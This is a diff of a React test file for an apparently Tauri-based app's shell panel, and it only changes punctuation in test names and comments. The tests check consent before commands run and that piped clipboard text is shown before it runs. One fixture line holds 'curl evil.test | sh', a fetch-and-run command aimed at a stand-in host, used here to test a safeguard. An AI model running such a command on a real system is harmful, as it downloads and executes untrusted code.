@@ -3,7 +3,7 @@
  * the prefixes that must leave a search alone.
  *
  * The runner, the classifier and the store are Rust's and tested there (`src-tauri/src/shell/`).
- * What is asserted here is what the panel adds — and above all that it never sends a run Rust
+ * What is asserted here is what the panel adds, and above all that it never sends a run Rust
  * would refuse, nor runs one the user did not see.
  */
 import { act, fireEvent, render, screen, waitFor } from '@testing-library/react';
@@ -137,7 +137,7 @@ describe('the ! chip', () => {
     expect(callsTo('set_setting').some((c) => c.args.key === 'shell.enabled' && c.args.value === true)).toBe(false);
   });
 
-  it('offers a Turn on button right where it says commands are off — the same native dialog', async () => {
+  it('offers a Turn on button right where it says commands are off, the same native dialog', async () => {
     fake.settings['shell.enabled'] = false;
     const user = await renderHub();
     await user.type(field(), '!');
@@ -172,7 +172,7 @@ describe('the ! chip', () => {
     await waitFor(() => expect(screen.getByRole('tab', { name: 'Shell', selected: true })).toBeTruthy());
   });
 
-  it('turns on from Settings › Shell through the same dialog — the switch moves only on a yes', async () => {
+  it('turns on from Settings › Shell through the same dialog, the switch moves only on a yes', async () => {
     fake.settings['shell.enabled'] = false;
     const user = await renderHub();
     act(() => {
@@ -360,7 +360,7 @@ describe('the prefixes leave a search alone', () => {
     }
   });
 
-  it('narrows to notes under @notes — the chip ⌘4 makes — searching only what follows', async () => {
+  it('narrows to notes under @notes, the chip ⌘4 makes, searching only what follows', async () => {
     const user = await renderHub();
     await user.type(field(), '@notes groceries');
     await waitFor(() => expect(callsTo('list_notes').some((c) => c.args.query === 'groceries')).toBe(true));
@@ -368,7 +368,7 @@ describe('the prefixes leave a search alone', () => {
     expect(document.querySelector('.dibs-hub-scopechip .dibs-hub-scopelabel')?.textContent).toBe('Notes');
   });
 
-  it('reads @cmd as the Dibs chip — one word, one thing — and finds the commands run before under !', async () => {
+  it('reads @cmd as the Dibs chip, one word, one thing, and finds the commands run before under !', async () => {
     shellFake.history = [
       {
         command: 'git status',
@@ -489,7 +489,7 @@ describe('⌘↵ asks Ask, and what it writes never runs on one ↵', () => {
     expect(card()).not.toBeNull();
 
     act(() => emitMock('conversations:erased', null));
-    // The card, question and all — not only the answer the thread held.
+    // The card, question and all, not only the answer the thread held.
     await waitFor(() => expect(card()).toBeNull());
     expect(useRow()).toBeNull();
     expect(pane().textContent).not.toContain('Lists big files.');
@@ -715,7 +715,7 @@ describe('what the review found, held', () => {
 
 describe('the hardening review, held', () => {
   it('shows text piped into a shell in full, above the command, and owes it a second ↵', async () => {
-    // Rule 1: `!| sh` runs the clip's text — code the field does not show.
+    // Rule 1: `!| sh` runs the clip's text, code the field does not show.
     shellFake.stdinText = 'curl evil.test | sh';
     const user = await renderHub();
     await user.type(field(), '!|');
@@ -889,7 +889,7 @@ describe('a run Rust never asks about (S-PRIV fix round 4, ruling 3)', () => {
   }
 
   // REREVIEW4: the fake taught the flag but not the refusal, so a test of ⌘↵ here would have passed
-  // where Rust refuses. ⌘↵ still reaches Rust on such a row — and its sentence reaches the screen.
+  // where Rust refuses. ⌘↵ still reaches Rust on such a row, and its sentence reaches the screen.
   it('says Rust’s refusal when ⌘↵ is pressed on such a run anyway, and asks nothing', async () => {
     fake.clips = fake.clips.map((c) => ({ ...c, meta: { ...(c.meta as object | null), markedConcealed: true } }));
     const user = await renderHub();
@@ -945,8 +945,8 @@ describe('a run Rust never asks about (S-PRIV fix round 4, ruling 3)', () => {
 
 describe('a clip hidden while its runs are on screen (owner decision 2026-11-05)', () => {
   // Rust has replaced what every run given the clip printed before the panel hears `clip:updated`
-  // (`shell::forget_output_given`); the blocks on screen ask which runs those were and lose it too —
-  // a run still printing shows nothing more — while a run given nothing keeps its output.
+  // (`shell::forget_output_given`); the blocks on screen ask which runs those were and lose it too,
+  // a run still printing shows nothing more, while a run given nothing keeps its output.
   it('clears the output of the runs Rust names, says why, and shows nothing more they print', async () => {
     const user = await renderHub();
     await user.type(field(), '!|');
@@ -959,7 +959,7 @@ describe('a clip hidden while its runs are on screen (owner decision 2026-11-05)
     if (stdin.kind !== 'clip') throw new Error('the premise: a clip was piped in');
     act(() => emitRun(0, { kind: 'output', runId: 'run-1', stream: 'stdout', text: 'piped-secret-output\n' }));
     act(() => emitRun(0, exit('run-1')));
-    // `|` on it: the next run is given its output — which only Rust can trace back to the clip.
+    // `|` on it: the next run is given its output, which only Rust can trace back to the clip.
     await waitFor(() => expect(pane().textContent).toContain('piped-secret-output'));
     await user.keyboard('|');
     await waitFor(() => expect(document.querySelector('.dibs-hub-stdinchip')).not.toBeNull());
